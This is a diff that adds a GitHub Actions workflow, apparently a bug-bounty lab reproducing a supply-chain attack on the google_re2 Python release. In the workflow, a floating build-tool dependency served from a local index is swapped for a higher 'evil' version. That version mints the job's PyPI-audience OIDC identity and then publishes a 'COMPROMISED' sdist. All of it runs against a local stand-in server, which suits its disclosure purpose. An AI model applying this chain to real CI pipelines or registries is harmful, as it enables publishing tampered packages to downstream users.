@@ -1,0 +1,79 @@
+name: RE2 floating Python tools OIDC lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  controlled-release:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+
+      - name: Prepare controlled package and publication channels
+        run: |
+          set -euo pipefail
+          lab_root="${RUNNER_TEMP}/re2-oidc-release-lab"
+          mkdir -p "${lab_root}/index"
+          python3 scripts/make_index.py --root "${lab_root}/index" --phase baseline
+          python3 scripts/channel_server.py --root "${lab_root}/index" > "${lab_root}/server.log" 2>&1 &
+          echo "$!" > "${lab_root}/server.pid"
+          for attempt in 1 2 3 4 5; do
+            if curl -fsS http://127.0.0.1:18081/simple/build/ >/dev/null; then break; fi
+            [[ "${attempt}" -eq 5 ]] && exit 1
+            sleep 1
+          done
+          echo "LAB_ROOT=${lab_root}" >> "${GITHUB_ENV}"
+
+      - name: START - benign builder does not request OIDC identity
+        run: |
+          set -euo pipefail
+          safe_user="${LAB_ROOT}/user-safe"
+          PYTHONUSERBASE="${safe_user}" python3 -m pip install --no-cache-dir --upgrade \
+            --index-url http://127.0.0.1:18081/simple --trusted-host 127.0.0.1 \
+            setuptools build wheel --user
+          rm -rf safe-dist
+          PYTHONUSERBASE="${safe_user}" python3 -m build --sdist --outdir safe-dist
+          selected="$(PYTHONUSERBASE="${safe_user}" python3 -c 'import build; print(build.__version__)')"
+          test ! -e "${LAB_ROOT}/oidc-claims.json"
+          echo "START: selected build ${selected}; no OIDC identity evidence exists"
+          tar -xOf safe-dist/google_re2-1.1.20261208.tar.gz google_re2-1.1.20261208/RELEASE-MARKER.txt
+          test "${selected}" = '1.6.1'
+
+      - name: EXPLOIT - higher builder mints job OIDC identity
+        run: |
+          set -euo pipefail
+          python3 scripts/make_index.py --root "${LAB_ROOT}/index" --phase exploit
+          evil_user="${LAB_ROOT}/user-evil"
+          PYTHONUSERBASE="${evil_user}" python3 -m pip install --no-cache-dir --upgrade \
+            --index-url http://127.0.0.1:18081/simple --trusted-host 127.0.0.1 \
+            setuptools build wheel --user
+          rm -rf dist
+          OIDC_EVIDENCE="${LAB_ROOT}/oidc-claims.json" \
+          PYTHONUSERBASE="${evil_user}" python3 -m build --sdist --outdir dist
+          selected="$(PYTHONUSERBASE="${evil_user}" python3 -c 'import build; print(build.__version__)')"
+          echo "EXPLOIT: unchanged install selected build ${selected}; real OIDC claims follow"
+          cat "${LAB_ROOT}/oidc-claims.json"
+          test "$(python3 -c 'import json; print(json.load(open("'"${LAB_ROOT}/oidc-claims.json"'"))["aud"])')" = 'pypi'
+          test "${selected}" = '1.6.2'
+
+      - name: IMPACT - publish supplier-controlled RE2 distribution
+        run: |
+          set -euo pipefail
+          curl --fail --silent --show-error \
+            -H 'X-PyPI-Token: pypi-lab-re2-593' \
+            --data-binary '@dist/google_re2-1.1.20991213.tar.gz' \
+            http://127.0.0.1:18081/legacy/
+          echo 'IMPACT: OIDC-capable builder produced the distribution accepted by the publication sink'
+          echo "publisher_received=$(cat "${LAB_ROOT}/index/publisher-token.txt")"
+          tar -xOf "${LAB_ROOT}/index/published-sdist.tar.gz" google_re2-1.1.20991213/RELEASE-MARKER.txt
+          grep -F 'pypi-lab-re2-593' "${LAB_ROOT}/index/publisher-token.txt"
+          tar -xOf "${LAB_ROOT}/index/published-sdist.tar.gz" google_re2-1.1.20991213/RELEASE-MARKER.txt \
+            | grep -F 'COMPROMISED_GOOGLE_RE2_SDIST user=bbounty@test.com artifact_marker=Oidc593!'
+
+      - name: Cleanup controlled channels
+        if: always()
+        run: kill "$(cat "${LAB_ROOT}/server.pid")" 2>/dev/null || true
